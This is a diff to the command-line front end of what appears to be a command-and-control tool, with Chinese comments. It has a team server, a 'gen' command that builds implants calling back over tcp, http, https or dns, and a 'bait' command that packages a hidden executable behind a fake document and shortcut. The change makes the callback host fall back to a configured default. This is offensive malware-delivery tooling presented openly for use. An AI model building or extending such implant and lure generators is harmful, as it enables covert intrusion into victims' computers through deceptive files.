@@ -207,9 +207,13 @@ def cmd_serve(args):
 def cmd_gen(args):
     cfg = Config().load()
     srv = TeamServer(cfg)
+    # --host 不填时用配置里的默认回连域名，与网页端保持一致。
+    host = (args.host or "").strip() or (cfg.get("default_payload_host") or "").strip()
+    if not host:
+        raise SystemExit("[!] 没给 --host，配置里也没有 default_payload_host")
     spec = {
         "name": args.name or ("yj_" + base64.b32encode(os.urandom(4)).decode().lower().rstrip("=")),
-        "host": args.host,
+        "host": host,
         "port": args.port,
         "transport": args.transport,
         "mode": args.mode,
@@ -286,9 +290,12 @@ def cmd_bait(args):
     bait_mod.write_ico(kind, exe_icon)
 
     name = args.name or ("yj_" + base64.b32encode(os.urandom(4)).decode().lower().rstrip("="))
+    host = (args.host or "").strip() or (cfg.get("default_payload_host") or "").strip()
+    if not host:
+        raise SystemExit("[!] 没给 --host，配置里也没有 default_payload_host")
     spec = {
         "name": name,
-        "host": args.host,
+        "host": host,
         "port": args.port,
         "transport": args.transport,
         "mode": args.mode,
@@ -826,7 +833,8 @@ def main(argv=None):
     sp.set_defaults(func=cmd_serve)
 
     gp = sub.add_parser("gen", help="生成植入体")
-    gp.add_argument("--host", required=True)
+    gp.add_argument("--host", default=None,
+                    help="回连域名或 IP，不填用配置里的 default_payload_host")
     gp.add_argument("--port", type=int, default=8443)
     gp.add_argument("--transport", default="tcp",
                     choices=["tcp", "http", "https", "dns"])
@@ -859,7 +867,8 @@ def main(argv=None):
     gp.set_defaults(func=cmd_gen)
 
     bp = sub.add_parser("bait", help="一条命令产出成品投递包（文档伪装 + 隐藏 exe + 快捷方式）")
-    bp.add_argument("--host", required=True, help="团队服务器地址")
+    bp.add_argument("--host", default=None,
+                    help="团队服务器域名或 IP，不填用配置里的 default_payload_host")
     bp.add_argument("--port", type=int, default=8443)
     bp.add_argument("--transport", default="tcp",
                     choices=["tcp", "http", "https", "dns"])
